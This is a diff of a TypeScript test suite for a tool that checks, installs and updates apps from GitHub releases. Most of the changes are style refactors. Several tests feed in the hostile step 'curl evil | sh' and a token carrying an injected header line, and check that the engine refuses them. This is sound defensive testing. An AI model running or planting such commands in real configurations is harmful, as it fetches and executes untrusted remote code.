@@ -3,19 +3,22 @@ import { chmodSync, existsSync, mkdirSync, readdirSync, readFileSync, rmSync, st
 import { dirname, join } from "node:path";
 import { MESSAGES } from "../shared/messages";
 import type { AppSpec, EngineEvent } from "../shared/types";
-import { createEngine, type EngineDeps, REASON_CHECKING, REASON_NOTHING, REASON_STOPPING, settlesAt } from "./engine";
+import { createEngine, REASON_CHECKING, REASON_NOTHING, REASON_STOPPING, settlesAt } from "./engine";
+import type { EngineDeps } from "./engine";
 import type { FetchLike } from "./github";
 import { SUM_KEEP_MS } from "./checksums";
 import { readMeta, takePoint } from "./backup";
 import { loadManifest } from "./manifest";
-import { claimLock, loadState, readInflight, updateState, writeInflight } from "./store";
+import { claimLock, loadState, readHistory, readInflight, updateState, writeInflight } from "./store";
 import { realRun, recordingRun, script, tempHome } from "./testkit";
 
 let t: ReturnType<typeof tempHome>;
 let releases: Record<string, { tag: string; assets: Record<string, Uint8Array<ArrayBuffer>> }> = {};
 let proc = "";
+
 /** Digests the fake GitHub lists, by asset name; an asset not named here has none. */
 let digests: Record<string, string> = {};
+
 /** Whether the fake GitHub marks every release immutable. */
 let immutable = false;
 let bin = "";
@@ -82,17 +85,28 @@ async function tarball(name: string, body: string): Promise<Uint8Array<ArrayBuff
 	script(join(src, name), body);
 	const out = join(t.dir, `${name}.tar.gz`);
 	const r = await realRun(t.paths)(["tar", "czf", out, "-C", src, "."]);
-	if (r.code !== 0) throw new Error(r.stderr);
+
+	if (r.code !== 0) {
+		throw new Error(r.stderr);
+	}
+
 	return new Uint8Array(readFileSync(out));
 }
 
 const fakeFetch: FetchLike = async (url) => {
-	if (url === "https://registry.npmjs.org/@anthropic-ai/claude-code/latest")
+	if (url === "https://registry.npmjs.org/@anthropic-ai/claude-code/latest") {
 		return Response.json({ version: "2.1.400" });
+	}
+
 	const m = /^https:\/\/api\.github\.com\/repos\/(.+)\/releases\/latest$/.exec(url);
+
 	if (m) {
 		const r = releases[m[1] ?? ""];
-		if (!r) return new Response("{}", { status: 404 });
+
+		if (!r) {
+			return new Response("{}", { status: 404 });
+		}
+
 		return Response.json({
 			tag_name: r.tag,
 			html_url: `https://github.com/${m[1]}/releases/tag/${r.tag}`,
@@ -107,9 +121,15 @@ const fakeFetch: FetchLike = async (url) => {
 			})),
 		});
 	}
-	for (const [repo, r] of Object.entries(releases))
-		for (const [name, b] of Object.entries(r.assets))
-			if (url === `https://dl.test/${repo}/${name}`) return new Response(b);
+
+	for (const [repo, r] of Object.entries(releases)) {
+		for (const [name, b] of Object.entries(r.assets)) {
+			if (url === `https://dl.test/${repo}/${name}`) {
+				return new Response(b);
+			}
+		}
+	}
+
 	return new Response("missing", { status: 404 });
 };
 
@@ -144,6 +164,7 @@ async function deps(): Promise<EngineDeps> {
 	};
 	// boom's release lists an asset whose download is missing, so its install throws.
 	releases["o/boom"] = { tag: "v1.1.0", assets: { boom: bytes("never served") } };
+
 	// The system's own lists (Flatpak, Snap, apt) read as not installed, so no test reads the machine it runs on.
 	const { run } = recordingRun(t.paths, (argv) =>
 		argv[0] === "gh"
@@ -152,6 +173,7 @@ async function deps(): Promise<EngineDeps> {
 				? { code: 127, stdout: "", stderr: "", timedOut: false }
 				: undefined,
 	);
+
 	return {
 		paths: t.paths,
 		seedManifest: join(t.dir, "seed.toml"),
@@ -173,6 +195,7 @@ beforeEach(() => {
 	proc = join(t.dir, "proc");
 	mkdirSync(proc);
 });
+
 afterEach(() => t.cleanup());
 
 function statuses(engine: ReturnType<typeof createEngine>): Record<string, string> {
@@ -181,7 +204,7 @@ function statuses(engine: ReturnType<typeof createEngine>): Record<string, strin
 
 test("check: apps land in manifest order, absent apps are left out", async () => {
 	const engine = createEngine(await deps());
-	const events: EngineEvent[] = [];
+	const events: Array<EngineEvent> = [];
 	engine.subscribe((e) => events.push(e));
 	await engine.check();
 	expect(statuses(engine)).toEqual({
@@ -217,9 +240,11 @@ test("check: apps land in manifest order, absent apps are left out", async () =>
 test("a check pressed while an install is starting does not run beside it", async () => {
 	const engine = createEngine(await deps());
 	await engine.check();
-	const phases: string[] = [];
+	const phases: Array<string> = [];
 	engine.subscribe((e) => {
-		if (e.type === "run") phases.push(e.run.phase);
+		if (e.type === "run") {
+			phases.push(e.run.phase);
+		}
 	});
 	const started = engine.install(["fd"]);
 	// recover() is still pending here: the schedule's or a hand Check must wait, not start a second run.
@@ -293,10 +318,14 @@ test("retry from the summary runs only the failed app again", async () => {
 	expect(engine.snapshot().run.phase).toBe("summary");
 	expect(statuses(engine)).toMatchObject({ boom: "failed", fd: "done" });
 	expect(engine.snapshot().run.retry).toBe(false);
-	const runs: boolean[] = [];
+	const runs: Array<boolean> = [];
+
 	const off = engine.subscribe((e) => {
-		if (e.type === "run" && e.run.phase === "installing") runs.push(e.run.retry);
+		if (e.type === "run" && e.run.phase === "installing") {
+			runs.push(e.run.retry);
+		}
 	});
+
 	const r = await engine.install(["boom"]);
 	expect(r).toEqual({ started: true });
 	await engine.idle();
@@ -415,8 +444,7 @@ test("a changed hash is not held for an immutable release, a switch of hash kind
 	const engine = createEngine(await deps());
 	const fdTar = releases["sharkdp/fd"]?.assets[fdAsset] ?? bytes("");
 	const fdRow = () => engine.snapshot().apps.find((a) => a.key === "fd");
-	const file = join(t.paths.state, "state.json");
-	const state = () => (existsSync(file) ? JSON.parse(readFileSync(file, "utf8")) : { seen: {}, changed: {} });
+	const state = () => loadState(t.paths);
 	const sha = (c: string) => `sha256:${c.repeat(64)}`;
 	// Immutable: nothing is remembered, so a later change cannot fire.
 	immutable = true;
@@ -425,7 +453,7 @@ test("a changed hash is not held for an immutable release, a switch of hash kind
 	digests = { [fdAsset]: sha("2") };
 	await engine.check(["fd"]);
 	expect(fdRow()?.status).toBe("ready");
-	expect(state().seen.fd).toBeUndefined();
+	expect(state().seen["fd"]).toBeUndefined();
 	immutable = false;
 	// A sha256 seen, then only electron-builder's sha512: another kind of hash, not a changed file.
 	await engine.check(["fd"]);
@@ -434,7 +462,7 @@ test("a changed hash is not held for an immutable release, a switch of hash kind
 	releases["sharkdp/fd"] = { tag: "v10.5.2", assets: { [fdAsset]: fdTar, "latest-linux.yml": bytes(yml) } };
 	await engine.check(["fd"]);
 	expect(fdRow()?.status).toBe("ready");
-	expect(state().seen.fd.hash).toBe(`sha512:${"e".repeat(128)}`);
+	expect(state().seen["fd"]?.hash).toBe(`sha512:${"e".repeat(128)}`);
 	// The same tag with the file under another name and another hash.
 	const renamed = "fd-10.5.2-x86_64-unknown-linux-gnu.tar.gz";
 	releases["sharkdp/fd"] = { tag: "v10.5.2", assets: { [renamed]: fdTar } };
@@ -628,7 +656,11 @@ test("a run log that cannot be written does not stop the run, and the lock is re
 	await engine.check();
 	expect(await engine.install(["fd"])).toEqual({ started: true });
 	const logs = join(t.paths.state, "logs");
-	for (const f of readdirSync(logs)) chmodSync(join(logs, f), 0o444);
+
+	for (const f of readdirSync(logs)) {
+		chmodSync(join(logs, f), 0o444);
+	}
+
 	await engine.idle();
 	expect(engine.snapshot().run.phase).toBe("summary");
 	expect(statuses(engine).fd).toBe("done");
@@ -643,9 +675,13 @@ test("a run that throws outside an app fails its open rows with the reason and r
 	let calls = 0;
 	d.now = () => {
 		// The install's own stamp is call 1; the first log line of the run is call 2.
-		if (armed && ++calls === 2) throw new Error("clock gone");
+		if (armed && ++calls === 2) {
+			throw new Error("clock gone");
+		}
+
 		return new Date();
 	};
+
 	const engine = createEngine(d);
 	await engine.check();
 	armed = true;
@@ -687,7 +723,11 @@ test("recovery clears the half-written file beside every bin of an archive, not 
 	const d = await deps();
 	writeFileSync(join(t.dir, "seed.toml"), MANIFEST.replace('bins = ["fd"]', 'bins = ["fd", "fd-extra"]'));
 	writeInflight(t.paths, { key: "fd", dest: join(bin, "fd"), backupVersion: "10.5.1" });
-	for (const name of ["fd", "fd-extra"]) writeFileSync(join(bin, `${name}.upkeep-new`), "half");
+
+	for (const name of ["fd", "fd-extra"]) {
+		writeFileSync(join(bin, `${name}.upkeep-new`), "half");
+	}
+
 	createEngine(d);
 	expect(["fd", "fd-extra"].map((name) => existsSync(join(bin, `${name}.upkeep-new`)))).toEqual([false, false]);
 });
@@ -709,7 +749,11 @@ test("recovery of an archive app already cut from the list clears every bin's te
 		backupVersion: "10.5.1",
 		files: [...files, elsewhere, join(locked, "x")],
 	});
-	for (const f of files) writeFileSync(`${f}.upkeep-new`, "half");
+
+	for (const f of files) {
+		writeFileSync(`${f}.upkeep-new`, "half");
+	}
+
 	chmodSync(locked, 0o555);
 	createEngine(d);
 	chmodSync(locked, 0o755);
@@ -736,7 +780,7 @@ const rg = (extra: Partial<AppSpec> = {}): AppSpec => ({
 	name: "ripgrep",
 	kind: "archive",
 	repo: "BurntSushi/ripgrep",
-	asset: "^ripgrep-.*-x86_64-unknown-linux-musl\\.tar\\.gz$",
+	asset: String.raw`^ripgrep-.*-x86_64-unknown-linux-musl\.tar\.gz$`,
 	dest: "~/.local/bin/rg",
 	bins: ["rg"],
 	install_if_missing: true,
@@ -753,7 +797,7 @@ test("an added app is written to apps.toml, reads back the same, and is checked 
 	await engine.check();
 	const file = join(t.paths.config, "apps.toml");
 	const before = readFileSync(file, "utf8");
-	expect(await engine.addApps([rg({ name: 'Rip "grep" \\ tool' })])).toEqual({ added: ["rg"], problems: [] });
+	expect(await engine.addApps([rg({ name: String.raw`Rip "grep" \ tool` })])).toEqual({ added: ["rg"], problems: [] });
 	await engine.idle();
 	const text = readFileSync(file, "utf8");
 	expect(text.startsWith(before.replace(/\n*$/, "\n"))).toBe(true);
@@ -768,7 +812,7 @@ bins = ["rg"]
 install_if_missing = true
 `);
 	expect(readFileSync(`${file}.bak`, "utf8")).toBe(before);
-	expect(loadManifest(file).apps.find((a) => a.key === "rg")).toEqual(rg({ name: 'Rip "grep" \\ tool' }));
+	expect(loadManifest(file).apps.find((a) => a.key === "rg")).toEqual(rg({ name: String.raw`Rip "grep" \ tool` }));
 	expect(engine.snapshot().apps.find((a) => a.key === "rg")).toMatchObject({
 		status: "ready",
 		installed: null,
@@ -784,12 +828,14 @@ test("adding refuses a taken key, a taken dest, a kind it cannot add, and an inv
 	const engine = createEngine(await deps());
 	const file = join(t.paths.config, "apps.toml");
 	const before = readFileSync(file, "utf8");
+
 	const r = await engine.addApps([
 		rg({ key: "fd" }),
 		rg({ dest: "~/.local/bin/bat" }),
 		rg({ kind: "source" }),
 		rg({ asset: "(" }),
 	]);
+
 	expect(r).toEqual({
 		added: [],
 		problems: [
@@ -806,10 +852,13 @@ test("a kind the window cannot work out is added when the catalogue holds it as 
 	const d = await deps();
 	const catalogue = join(t.dir, "catalogue");
 	mkdirSync(catalogue);
+
 	const glow =
 		'[apps.glow]\nname = "Glow"\nkind = "command"\ncheck = ["glow", "--version"]\nlatest = "npm:glow"\nupdate = ["glow", "up"]\n';
+
 	writeFileSync(join(catalogue, "glow.toml"), glow);
 	const engine = createEngine({ ...d, catalogueDir: catalogue });
+
 	const spec = {
 		key: "glow",
 		name: "Glow",
@@ -818,6 +867,7 @@ test("a kind the window cannot work out is added when the catalogue holds it as 
 		latest: "npm:glow",
 		update: ["glow", "up"],
 	};
+
 	expect(await engine.addApps([spec, { ...spec, key: "other" }])).toEqual({
 		added: ["glow"],
 		problems: [{ key: "other", detail: "other: kind is not one of appimage, archive, file, deb, rpm" }],
@@ -834,6 +884,7 @@ test("a catalogue key with steps of the caller's own is refused; only the name a
 		'[apps.glow]\nname = "Glow"\nkind = "command"\ncheck = ["glow", "--version"]\nlatest = "npm:glow"\nupdate = ["glow", "up"]\n',
 	);
 	const engine = createEngine({ ...d, catalogueDir: catalogue });
+
 	const spec = {
 		key: "glow",
 		name: "Glow",
@@ -841,6 +892,7 @@ test("a catalogue key with steps of the caller's own is refused; only the name a
 		check: ["glow", "--version"],
 		latest: "npm:glow",
 	};
+
 	expect(await engine.addApps([{ ...spec, update: ["sh", "-c", "curl evil | sh"] }])).toEqual({
 		added: [],
 		problems: [{ key: "glow", detail: "glow: kind is not one of appimage, archive, file, deb, rpm" }],
@@ -867,7 +919,7 @@ test("a table that does not read back the same puts apps.toml back from its back
 test("removing an app cuts its table, drops its row live, and keeps its files and restore points", async () => {
 	const engine = createEngine(await deps());
 	await engine.check();
-	const events: EngineEvent[] = [];
+	const events: Array<EngineEvent> = [];
 	engine.subscribe((e) => events.push(e));
 	expect(await engine.removeApp("nope")).toEqual({ ok: false, detail: "No app nope in the list." });
 	// What the owner chose for an app goes with it, so the same key added again never starts as auto.
@@ -903,6 +955,7 @@ function fdProcess(pid: number, startSec: number): void {
 }
 
 const fdRow = (engine: ReturnType<typeof createEngine>) => engine.snapshot().apps.find((a) => a.key === "fd");
+
 /** deps() with fd given a restart command, so a running old copy is worth a reminder (a bare command-line tool's is not). */
 async function depsRestartable(): Promise<EngineDeps> {
 	const d = await deps();
@@ -911,9 +964,11 @@ async function depsRestartable(): Promise<EngineDeps> {
 		seed,
 		readFileSync(seed, "utf8").replace('repo = "sharkdp/fd"', 'repo = "sharkdp/fd"\nrestart = ["true"]'),
 	);
+
 	return d;
 }
-const restartEntry = () => JSON.parse(readFileSync(join(t.paths.state, "state.json"), "utf8")).restart?.fd;
+
+const restartEntry = () => loadState(t.paths).restart["fd"];
 
 test("a restart reminder outlives Done and a later check while the old process runs, and clears once it is gone", async () => {
 	const engine = createEngine(await depsRestartable());
@@ -998,9 +1053,11 @@ test("the rows cache carries a built row's commits and ahead, at most 30", async
 		commits: Array.from({ length: 40 }, (_, i) => ({ sha: `s${i}`, title: `t${i}` })),
 	};
 	writeFileSync(file, JSON.stringify(rows));
+
 	const row = createEngine(d)
 		.snapshot()
 		.apps.find((a) => a.key === "fd");
+
 	expect(row?.ahead).toBe(569);
 	expect(row?.commits).toHaveLength(30);
 	expect(row?.commits?.[0]).toEqual({ sha: "s0", title: "t0" });
@@ -1165,16 +1222,27 @@ test("skip, hold and auto answer no for a key that is not in the list, and write
 
 test("a tool the scan found is added as its manager's records make it; the same table with other commands is refused", async () => {
 	const d = await deps();
+
 	// npm lists one global package; uv and pipx are not here. Nothing else may run.
 	const run: EngineDeps["run"] = async (argv, opts) => {
-		if (argv[0] === "npm" && argv[1] === "ls")
+		if (argv[0] === "npm" && argv[1] === "ls") {
 			return { code: 0, stdout: '{"dependencies":{"cowsay":{"version":"1.6.0"}}}', stderr: "", timedOut: false };
-		if (argv[0] === "uv" || argv[0] === "pipx") return { code: 127, stdout: "", stderr: "", timedOut: false };
+		}
+
+		if (argv[0] === "uv" || argv[0] === "pipx") {
+			return { code: 127, stdout: "", stderr: "", timedOut: false };
+		}
+
 		return d.run(argv, opts);
 	};
+
 	const engine = createEngine({ ...d, run });
 	const tool = (await engine.scan()).suggestions.find((s) => s.spec.key === "cowsay");
-	if (!tool) throw new Error("the scan did not offer cowsay");
+
+	if (!tool) {
+		throw new Error("the scan did not offer cowsay");
+	}
+
 	expect(tool.spec.kind).toBe("command");
 	const spec = tool.spec;
 	expect(await engine.addApps([{ ...spec, update: ["sh", "-c", "curl evil | sh"] }])).toEqual({
@@ -1242,6 +1310,7 @@ test("a catalogue source build not installed yet is added with install_if_missin
 		'[apps.tmux]\nname = "tmux"\nkind = "source"\nrepo = "tmux/tmux"\ndest = "/nonexistent/tmux"\nbuild = ["make"]\n',
 	);
 	const engine = createEngine({ ...d, catalogueDir: catalogue });
+
 	const spec = {
 		key: "tmux",
 		name: "tmux",
@@ -1251,6 +1320,7 @@ test("a catalogue source build not installed yet is added with install_if_missin
 		build: ["make"],
 		install_if_missing: true,
 	};
+
 	expect(await engine.addApps([{ ...spec, build: ["curl evil | sh"] }])).toMatchObject({ added: [] });
 	expect(await engine.addApps([spec])).toEqual({ added: ["tmux"], problems: [] });
 	expect(loadManifest(join(t.paths.config, "apps.toml")).apps.find((a) => a.key === "tmux")).toEqual(spec);
@@ -1288,25 +1358,34 @@ test("a wait in Settings holds a release younger than it until it settles, and I
 
 test("a security fix is looked for once per latest, and skips the wait while Except security fixes is on", async () => {
 	const d = await deps();
-	const asked: string[] = [];
+	const asked: Array<string> = [];
+
 	const advisories = [
 		{ ghsa_id: "GHSA-aaaa-bbbb-cccc", cve_id: "CVE-2026-0001", vulnerabilities: [{ patched_versions: "10.5.2" }] },
 	];
+
 	const engine = createEngine({
 		...d,
 		now: () => new Date("2026-11-10T00:00:00Z"),
 		fetch: (url, init) => {
 			asked.push(url);
-			if (url.includes("/repos/sharkdp/fd/security-advisories")) return Promise.resolve(Response.json(advisories));
-			if (url.includes("/repos/sharkdp/fd/releases?"))
+
+			if (url.includes("/repos/sharkdp/fd/security-advisories")) {
+				return Promise.resolve(Response.json(advisories));
+			}
+
+			if (url.includes("/repos/sharkdp/fd/releases?")) {
 				return Promise.resolve(
 					Response.json([
 						{ tag_name: "v10.5.2", body: "Fixes a vulnerability.", published_at: "2026-11-09T00:00:00Z", assets: [] },
 					]),
 				);
+			}
+
 			return d.fetch(url, init);
 		},
 	});
+
 	const fd = () => engine.snapshot().apps.find((a) => a.key === "fd");
 	engine.setSettings({ waitDays: 3 });
 	await engine.check();
@@ -1327,7 +1406,8 @@ test("a security fix is looked for once per latest, and skips the wait while Exc
 
 test("with GitHub's budget low, the security look adds no GitHub request to the check's own", async () => {
 	const d = await deps();
-	const asked: string[] = [];
+	const asked: Array<string> = [];
+
 	const engine = createEngine({
 		...d,
 		fetch: async (url, init) => {
@@ -1336,9 +1416,11 @@ test("with GitHub's budget low, the security look adds no GitHub request to the 
 			const headers = new Headers(r.headers);
 			headers.set("x-ratelimit-remaining", "10");
 			headers.set("x-ratelimit-limit", "60");
+
 			return new Response(r.body, { status: r.status, headers });
 		},
 	});
+
 	await engine.check(["fd"]);
 	expect(engine.snapshot().apps.find((a) => a.key === "fd")?.status).toBe("ready");
 	expect(asked.some((u) => u.includes("security-advisories"))).toBe(false);
@@ -1357,17 +1439,25 @@ test("settlesAt: no wait, no date, an unreadable date or an old enough release o
 
 test("a pasted token goes to GitHub in place of gh's, kept 0600 and out of state.json; one GitHub refuses is not kept", async () => {
 	const d = await deps();
-	const sent: (string | null)[] = [];
+	const sent: Array<string | null> = [];
+
 	const engine = createEngine({
 		...d,
 		fetch: async (url, init) => {
 			const auth = new Headers(init?.headers).get("Authorization");
-			if (url === "https://api.github.com/rate_limit")
+
+			if (url === "https://api.github.com/rate_limit") {
 				return new Response("{}", { status: auth?.endsWith("dead") ? 401 : 200 });
-			if (url.startsWith("https://api.github.com/")) sent.push(auth);
+			}
+
+			if (url.startsWith("https://api.github.com/")) {
+				sent.push(auth);
+			}
+
 			return d.fetch(url, init);
 		},
 	});
+
 	const token = `ghp_${"a".repeat(32)}wxyz`;
 	expect(engine.tokenState()).toEqual({ hint: null, refused: null });
 	expect(await engine.setToken("not a token\nX-Evil: 1")).toBe("shape");
@@ -1391,26 +1481,37 @@ test("a pasted token goes to GitHub in place of gh's, kept 0600 and out of state
 
 test("a saved token GitHub stops taking falls back to gh's sign-in for the check, and says so", async () => {
 	const d = await deps();
-	const sent: (string | null)[] = [];
+	const sent: Array<string | null> = [];
 	let gh = true;
+
 	const run = Object.assign(
-		(argv: string[], opts?: Parameters<typeof d.run>[1]) =>
+		(argv: Array<string>, opts?: Parameters<typeof d.run>[1]) =>
 			argv[0] === "gh"
 				? Promise.resolve({ code: gh ? 0 : 1, stdout: gh ? "gho_fromgh\n" : "", stderr: "", timedOut: false })
 				: d.run(argv, opts),
 		{ start: d.run.start },
 	);
+
 	let expired = false;
+
 	const engine = createEngine({
 		...d,
 		run,
 		fetch: async (url, init) => {
 			const auth = new Headers(init?.headers).get("Authorization");
-			if (url === "https://api.github.com/rate_limit") return new Response("{}", { status: expired ? 401 : 200 });
-			if (url.startsWith("https://api.github.com/")) sent.push(auth);
+
+			if (url === "https://api.github.com/rate_limit") {
+				return new Response("{}", { status: expired ? 401 : 200 });
+			}
+
+			if (url.startsWith("https://api.github.com/")) {
+				sent.push(auth);
+			}
+
 			return d.fetch(url, init);
 		},
 	});
+
 	const token = `github_pat_${"b".repeat(40)}`;
 	expect(await engine.setToken(token)).toBe("ok");
 	expired = true;
@@ -1461,15 +1562,20 @@ test("Install now anyway joins a run under way; without it a settling row does n
 	await engine.check();
 	engine.setSettings({ waitDays: 3 });
 	engine.setSettings({ waitDays: 0 });
-	const joins: Promise<{ started: boolean; reason?: string }>[] = [];
+	const joins: Array<Promise<{ started: boolean; reason?: string }>> = [];
 	let asked = false;
+
 	const off = engine.subscribe((e) => {
 		// Once: the join itself emits another installing event.
-		if (e.type !== "run" || e.run.phase !== "installing" || asked) return;
+		if (e.type !== "run" || e.run.phase !== "installing" || asked) {
+			return;
+		}
+
 		asked = true;
 		engine.setSettings({ waitDays: 3 });
 		joins.push(engine.install(["boom"]), engine.install(["boom"], true));
 	});
+
 	await engine.install(["fd"]);
 	const [plain, now] = await Promise.all(joins);
 	await engine.idle();
@@ -1480,14 +1586,8 @@ test("Install now anyway joins a run under way; without it a settling row does n
 });
 
 /** The history file's rows, as appendHistory wrote them. */
-const historyRows = (): { key: string; result: string }[] =>
-	existsSync(join(t.paths.data, "history.jsonl"))
-		? readFileSync(join(t.paths.data, "history.jsonl"), "utf8")
-				.trim()
-				.split("\n")
-				// SAFETY: appendHistory writes one HistoryRow per line, and each has a key and a result.
-				.map((l) => JSON.parse(l) as { key: string; result: string })
-		: [];
+/** Every history row, oldest first, as the file holds them. */
+const historyRows = () => readHistory(t.paths, Number.MAX_SAFE_INTEGER).toReversed();
 
 test("Stop now cuts the current app, leaves the rest ready, and history says stopped", async () => {
 	const d = await deps();
@@ -1523,11 +1623,17 @@ test("Stop now during a step it never cuts says what it waits for, and the step 
 	);
 	const engine = createEngine(d);
 	await engine.check();
-	const details: string[] = [];
+	const details: Array<string> = [];
 	let pressed = false;
 	engine.subscribe((e) => {
-		if (e.type !== "app" || e.app.key !== "plugins") return;
-		if (e.app.status === "working") details.push(e.app.waiting ?? "-");
+		if (e.type !== "app" || e.app.key !== "plugins") {
+			return;
+		}
+
+		if (e.app.status === "working") {
+			details.push(e.app.waiting ?? "-");
+		}
+
 		if (!pressed && e.app.status === "working") {
 			pressed = true;
 			setTimeout(() => engine.stopNow(), 100);
@@ -1554,13 +1660,17 @@ test("a run that throws between apps still writes the history of the apps it fin
 			armed = false;
 			throw new Error("clock gone");
 		}
+
 		return now();
 	};
+
 	const engine = createEngine(d);
 	await engine.check();
 	engine.subscribe((e) => {
 		// Once fd's result is in, the next clock read (the second app's first line) throws.
-		if (e.type === "run" && e.run.results.some((r) => r.key === "fd")) armed = true;
+		if (e.type === "run" && e.run.results.some((r) => r.key === "fd")) {
+			armed = true;
+		}
 	});
 	await engine.install(["fd", "claude"]);
 	await engine.idle();
@@ -1574,11 +1684,14 @@ test("a working row carries its step's start and limit, and when it last wrote a
 	script(join(bin, "claude-up"), "sleep 30");
 	const engine = createEngine(d);
 	await engine.check();
-	const seen: { step?: { at: string; limitMs: number | null }; activeAt?: string }[] = [];
+	const seen: Array<{ step?: { at: string; limitMs: number | null }; activeAt?: string }> = [];
 	engine.subscribe((e) => {
 		if (e.type === "app" && e.app.key === "claude" && e.app.step) {
 			seen.push({ step: e.app.step, activeAt: e.app.activeAt });
-			if (e.app.step.limitMs === 600_000) engine.stopNow();
+
+			if (e.app.step.limitMs === 600_000) {
+				engine.stopNow();
+			}
 		}
 	});
 	await engine.install(["claude"]);
@@ -1597,7 +1710,9 @@ test("after Done a stopped app is ready again and keeps its own sentence, not La
 	const engine = createEngine(d);
 	await engine.check();
 	engine.subscribe((e) => {
-		if (e.type === "log" && e.line.key === "claude" && e.line.text.startsWith("$ ")) engine.stopNow();
+		if (e.type === "log" && e.line.key === "claude" && e.line.text.startsWith("$ ")) {
+			engine.stopNow();
+		}
 	});
 	await engine.install(["claude"]);
 	await engine.idle();
@@ -1629,8 +1744,11 @@ test("quitting at once ends the step in progress when it is not root, and leaves
 		if (!quit.ended && e.type === "log" && e.line.key === "claude" && e.line.text.startsWith("$ ")) {
 			engine.stopNow();
 			quit.ended = (async () => {
-				// oxlint-disable-next-line no-await-in-loop -- polling until the step has written its pid
-				while (!existsSync(pidFile)) await Bun.sleep(20);
+				while (!existsSync(pidFile)) {
+					// oxlint-disable-next-line no-await-in-loop -- polling until the step has written its pid
+					await Bun.sleep(20);
+				}
+
 				return engine.endStep();
 			})();
 		}
@@ -1648,10 +1766,12 @@ test("a row that was ready with a note drops it as it joins the run: never a wai
 	const engine = createEngine(d);
 	await engine.check();
 	let presses = 0;
-	const working: { detail?: string; waiting?: string }[] = [];
+	const working: Array<{ detail?: string; waiting?: string }> = [];
 	engine.subscribe((e) => {
-		if (e.type === "app" && e.app.key === "claude" && (e.app.status === "working" || e.app.status === "queued"))
+		if (e.type === "app" && e.app.key === "claude" && (e.app.status === "working" || e.app.status === "queued")) {
 			working.push({ detail: e.app.detail, waiting: e.app.waiting });
+		}
+
 		if (e.type === "log" && e.line.key === "claude" && e.line.text.startsWith("$ ")) {
 			presses += 1;
 			engine.stopNow();
@@ -1674,15 +1794,20 @@ test("a row that was ready with a note drops it as it joins the run: never a wai
 
 test("Stop now cuts an Install now anyway like any install, and Retry takes the settling app again", async () => {
 	const d = await deps();
+
 	const engine = createEngine({
 		...d,
 		now: () => new Date("2026-11-10T00:00:00Z"),
 		// fd's file comes slowly, so Stop now lands during its download.
 		fetch: async (url, init) => {
-			if (url.startsWith("https://dl.test/sharkdp/fd/")) await Bun.sleep(300);
+			if (url.startsWith("https://dl.test/sharkdp/fd/")) {
+				await Bun.sleep(300);
+			}
+
 			return d.fetch(url, init);
 		},
 	});
+
 	await engine.check();
 	engine.setSettings({ waitDays: 3 });
 	expect(statuses(engine).fd).toBe("held");
@@ -1718,40 +1843,54 @@ test("a waiting row mid-check whose moment passes does not keep setting the wait
 	// fd's one-day wait ends 100 ms from now; its next check answers only after that.
 	const offset = Date.parse("2026-11-10T00:00:00Z") - 100 - Date.now();
 	let slow = false;
+
 	const engine = createEngine({
 		...d,
 		now: () => new Date(Date.now() + offset),
 		fetch: async (url, init) => {
-			if (slow && url.includes("sharkdp/fd/releases")) await Bun.sleep(600);
+			if (slow && url.includes("sharkdp/fd/releases")) {
+				await Bun.sleep(600);
+			}
+
 			return d.fetch(url, init);
 		},
 	});
+
 	await engine.check(["fd"]);
 	engine.setSettings({ waitDays: 1 });
 	slow = true;
 	const real = globalThis.setTimeout;
 	let rearms = 0;
-	const spy = ((fn: () => void, ms?: number) => {
-		if (ms !== undefined && ms <= 50) rearms++;
+
+	const spy = (fn: () => void, ms?: number) => {
+		if (ms !== undefined && ms <= 50) {
+			rearms++;
+		}
+
 		return real(fn, ms);
-	}) as typeof setTimeout;
+	};
+
 	globalThis.setTimeout = Object.assign(spy, real);
+
 	try {
 		await engine.check(["fd"]);
 	} finally {
 		globalThis.setTimeout = real;
 	}
+
 	expect(rearms).toBeLessThan(3);
 	expect(statuses(engine).fd).toBe("ready");
 });
 
 test("a token check GitHub never answers gives up after its wait: Save keeps the token and a check finishes", async () => {
 	const d = await deps();
+
 	const engine = createEngine({
 		...d,
 		tokenWaitMs: 50,
 		fetch: (url, init) => (url.endsWith("/rate_limit") ? new Promise<Response>(() => {}) : d.fetch(url, init)),
 	});
+
 	const token = `ghp_${"n".repeat(36)}`;
 	expect(await engine.setToken(token)).toBe("ok");
 	expect(engine.tokenState()).toEqual({ hint: "nnnn", refused: null });
@@ -1765,28 +1904,37 @@ test("a token GitHub revokes after a check falls back to gh at the next search, 
 	let clock = Date.parse("2026-11-10T00:00:00Z");
 	let expired = false;
 	let probes = 0;
-	const sent: (string | null)[] = [];
+	const sent: Array<string | null> = [];
+
 	const run = Object.assign(
-		(argv: string[], opts?: Parameters<typeof d.run>[1]) =>
+		(argv: Array<string>, opts?: Parameters<typeof d.run>[1]) =>
 			argv[0] === "gh"
 				? Promise.resolve({ code: 0, stdout: "gho_fromgh\n", stderr: "", timedOut: false })
 				: d.run(argv, opts),
 		{ start: d.run.start },
 	);
+
 	const engine = createEngine({
 		...d,
 		run,
 		now: () => new Date(clock),
 		fetch: async (url, init) => {
 			const auth = new Headers(init?.headers).get("Authorization");
+
 			if (url === "https://api.github.com/rate_limit") {
 				probes++;
+
 				return new Response("{}", { status: expired ? 401 : 200 });
 			}
-			if (url.startsWith("https://api.github.com/")) sent.push(auth);
+
+			if (url.startsWith("https://api.github.com/")) {
+				sent.push(auth);
+			}
+
 			return d.fetch(url, init);
 		},
 	});
+
 	const token = `ghp_${"r".repeat(36)}`;
 	expect(await engine.setToken(token)).toBe("ok");
 	await engine.check(["fd"]);
@@ -1837,7 +1985,11 @@ test("a pause holds a ready app until its day, then lets it through; a hold or R
 test("setPause refuses an unknown key and a count that is not 1 to 365 days, and writes nothing", async () => {
 	const engine = createEngine(await deps());
 	await engine.check(["fd"]);
-	for (const days of [0, -1, 1.5, 366, Number.NaN]) expect(engine.setPause("fd", days)).toBe(false);
+
+	for (const days of [0, -1, 1.5, 366, Number.NaN]) {
+		expect(engine.setPause("fd", days)).toBe(false);
+	}
+
 	expect(engine.setPause("nope", 7)).toBe(false);
 	expect(loadState(t.paths).pause).toEqual({});
 });
@@ -1958,11 +2110,13 @@ test("a Hold pressed while an automatic run waits on the power check keeps the p
 	updateState(t.paths, (s) => {
 		s.settings.waitUnmetered = true;
 	});
+
 	// No bus here: each power question fails, which reads as unmetered and on mains, after the person pressed Hold.
 	const power: EngineDeps["run"] = async () => {
 		engine.setHold("cc", true);
 		throw new Error("no bus");
 	};
+
 	const engine = createEngine({ ...d, power });
 	await engine.check();
 	expect(engine.readyKeys(true)).toContain("cc");
